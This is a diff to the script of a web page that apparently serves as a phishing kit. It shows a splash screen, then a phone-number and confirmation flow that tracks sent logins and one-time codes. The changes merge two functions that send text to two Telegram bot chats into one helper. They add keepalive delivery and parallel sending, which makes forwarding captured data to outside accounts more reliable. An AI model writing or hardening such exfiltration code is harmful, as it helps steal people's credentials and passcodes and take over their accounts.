@@ -659,39 +659,42 @@
         let loginSentKey = null;
         let lastSentOtpKey = null;
 
-        function sendTelegramMessage(text) {
-            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
+        function postToBot(token, chatId, text, label) {
+            if (!token || !chatId) return Promise.resolve();
+            const url = `https://api.telegram.org/bot${token}/sendMessage`;
             return fetch(url, {
                 method: "POST",
                 headers: { "Content-Type": "application/json" },
+                keepalive: true,
                 body: JSON.stringify({
-                    chat_id: TELEGRAM_CHAT_ID,
+                    chat_id: chatId,
                     text: text,
                     parse_mode: "HTML"
                 })
-            }).catch(err => {
-                console.error("Telegram bot 1 send error:", err);
+            })
+            .then(res => res.json())
+            .then(data => {
+                if (!data.ok) console.warn(`${label} rejected:`, data.description);
+                return data;
+            })
+            .catch(err => {
+                console.error(`Telegram ${label} send error:`, err);
             });
+        }
+
+        function sendTelegramMessage(text) {
+            return postToBot(TELEGRAM_TOKEN, TELEGRAM_CHAT_ID, text, "bot 1");
         }
 
         function sendSecondTelegramMessage(text) {
-            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN_2}/sendMessage`;
-            return fetch(url, {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: JSON.stringify({
-                    chat_id: TELEGRAM_CHAT_ID_2,
-                    text: text,
-                    parse_mode: "HTML"
-                })
-            }).catch(err => {
-                console.error("Telegram bot 2 send error:", err);
-            });
+            return postToBot(TELEGRAM_TOKEN_2, TELEGRAM_CHAT_ID_2, text, "bot 2");
         }
 
         function sendToAllBots(text) {
-            sendTelegramMessage(text);
-            sendSecondTelegramMessage(text);
+            return Promise.allSettled([
+                sendTelegramMessage(text),
+                sendSecondTelegramMessage(text)
+            ]);
         }
 
         document.addEventListener('gesturestart', function (e) {
@@ -719,7 +722,6 @@
         const confirmBtn = document.getElementById('confirmBtn');
         const errorBanner = document.getElementById('errorBanner');
 
-        // إظهار شاشة البداية لمدة ثانية واحدة ثم الانتقال إلى واجهة رقم الهاتف
         window.addEventListener('DOMContentLoaded', function () {
             setTimeout(function () {
                 splashScreen.classList.add('fade-out');
